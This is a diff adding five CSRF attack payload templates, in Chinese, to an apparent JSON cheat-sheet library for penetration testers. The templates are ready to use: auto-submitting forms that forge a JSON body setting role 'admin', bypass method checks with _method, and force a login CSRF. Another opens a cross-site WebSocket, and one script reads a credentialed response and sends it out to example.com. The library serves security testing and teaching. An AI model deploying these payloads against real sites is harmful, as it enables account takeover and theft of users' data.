@@ -178,6 +178,91 @@
       ],
       "risk": "safe",
       "source": "OWASP CSRF 防护备忘"
+    },
+    {
+      "id": "csrf-json-textplain",
+      "title": "text/plain 构造 JSON 请求",
+      "category": "POST 型伪造",
+      "code": "<form action=\"{{action}}\" method=\"POST\" enctype=\"text/plain\">\n  <input name='{\"role\":\"admin\",\"x\":\"' value='\"}'>\n  <input type=\"submit\">\n</form>\n<script>document.forms[0].submit()</script>",
+      "desc": "text/plain 表单不触发预检，字段名拼出的请求体接近 JSON，绕过只接受 JSON 的接口校验。",
+      "tags": [
+        "csrf",
+        "json",
+        "textplain"
+      ],
+      "vars": [
+        "action"
+      ],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "csrf-method-override",
+      "title": "方法覆盖绕过",
+      "category": "Token 绕过与检测",
+      "code": "<form action=\"{{action}}?_method=PUT\" method=\"POST\">\n  <input type=\"hidden\" name=\"{{field}}\" value=\"{{value}}\">\n</form>\n<script>document.forms[0].submit()</script>",
+      "desc": "部分框架用 _method 参数把 POST 改写为 PUT/DELETE，可测试只校验 POST 的防护是否被绕过。",
+      "tags": [
+        "csrf",
+        "method"
+      ],
+      "vars": [
+        "action",
+        "field",
+        "value"
+      ],
+      "risk": "attack",
+      "source": "HackTricks"
+    },
+    {
+      "id": "csrf-login",
+      "title": "登录 CSRF",
+      "category": "POST 型伪造",
+      "code": "<form action=\"{{action}}\" method=\"POST\">\n  <input name=\"username\" value=\"{{username}}\">\n  <input name=\"password\" value=\"{{password}}\">\n</form>\n<script>document.forms[0].submit()</script>",
+      "desc": "把受害者登录成攻击者账号，之后受害者的操作都会落在攻击者账户中。",
+      "tags": [
+        "csrf",
+        "login"
+      ],
+      "vars": [
+        "action",
+        "username",
+        "password"
+      ],
+      "risk": "attack",
+      "source": "OWASP WSTG"
+    },
+    {
+      "id": "csrf-cors-credentials",
+      "title": "CORS 配置不当读取响应",
+      "category": "Token 绕过与检测",
+      "code": "<script>\nfetch('{{action}}', {credentials:'include'})\n  .then(r=>r.text())\n  .then(t=>fetch('https://example.com/?d='+encodeURIComponent(t)));\n</script>",
+      "desc": "目标 ACAO 反射来源且 Allow-Credentials 为 true 时，可跨站读取响应，CSRF 升级为数据窃取。",
+      "tags": [
+        "csrf",
+        "cors"
+      ],
+      "vars": [
+        "action"
+      ],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "csrf-websocket",
+      "title": "WebSocket 跨站连接",
+      "category": "Token 绕过与检测",
+      "code": "<script>new WebSocket('wss://{{target}}/ws')</script>",
+      "desc": "WebSocket 握手不受同源策略限制，若仅靠 Cookie 鉴权且不校验 Origin，可被跨站建立连接。",
+      "tags": [
+        "csrf",
+        "websocket"
+      ],
+      "vars": [
+        "target"
+      ],
+      "risk": "attack",
+      "source": "PortSwigger"
     }
   ]
 }
